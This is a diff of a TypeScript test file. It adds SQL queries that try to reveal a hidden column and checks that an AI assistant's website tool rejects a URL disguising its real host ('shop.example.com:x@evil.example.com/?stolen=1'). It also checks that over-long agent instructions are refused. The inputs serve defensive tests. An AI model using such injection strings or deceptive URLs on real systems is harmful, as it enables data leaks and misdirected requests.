@@ -119,8 +119,20 @@ describe("removed tables and fields", () => {
       "SELECT '--', * FROM jobs",
       "SELECT 1,2,3,4,5,6,7 UNION ALL SELECT\n* FROM jobs",
       'SELECT "PRICE" FROM jobs',
-    ])
-      await expect(sql(query), query).rejects.toThrow();
+      "SELECT [price] FROM jobs",
+      "SELECT 1 AS [a'], * FROM jobs --'",
+      "SELECT j.* FROM jobs AS j NATURAL JOIN (SELECT id FROM jobs)",
+    ]) {
+      const shown = await sql(query).then(
+        ({ rows }) => JSON.stringify(rows),
+        () => "",
+      );
+      // SQLite reads an unknown "name" in double quotes as text, which is harmless.
+      expect(shown, query).not.toContain("77");
+    }
+    expect((await b.owner.data(b.id, "live", { op: "sql", sql: "SELECT price FROM jobs" })).rows).toEqual([
+      { price: 77 },
+    ]);
     const list = await member.data(b.id, "live", { op: "list", table: "jobs" });
     expect(list.rows[0]).not.toHaveProperty("price");
     await expect(
@@ -153,6 +165,30 @@ describe("the assistant", () => {
     await b.owner.call(b.id, "chat.send", { threadId: thread.id, text });
     await b.live.idle(thread.id);
     expect(b.live.snapshot?.approvals[0]).toMatchObject({ rule: "websites", status: "waiting" });
+  });
+
+  it("is not fooled by an address that hides its real host", async () => {
+    const b = await business();
+    const url = "https://shop.example.com:x@evil.example.com/?stolen=1";
+    const { reply } = await play(b.owner, b.live, b.id, [
+      { tool: "read_website", args: { url } },
+      { text: "ok" },
+    ]);
+    expect(reply?.parts[0]).toMatchObject({
+      status: "failed",
+      detail: expect.stringContaining("not a public web address"),
+    });
+  });
+
+  it("refuses an approval nobody could read in full", async () => {
+    const b = await business();
+    const agent = { name: "Helper", instructions: "x".repeat(9000) };
+    const { reply } = await play(b.owner, b.live, b.id, [
+      { tool: "save_agent", args: agent },
+      { text: "ok" },
+    ]);
+    expect(reply?.parts[0]).toMatchObject({ status: "failed" });
+    expect(b.live.snapshot?.approvals).toHaveLength(0);
   });
 
   it("shows what an agent may do before creating it", async () => {
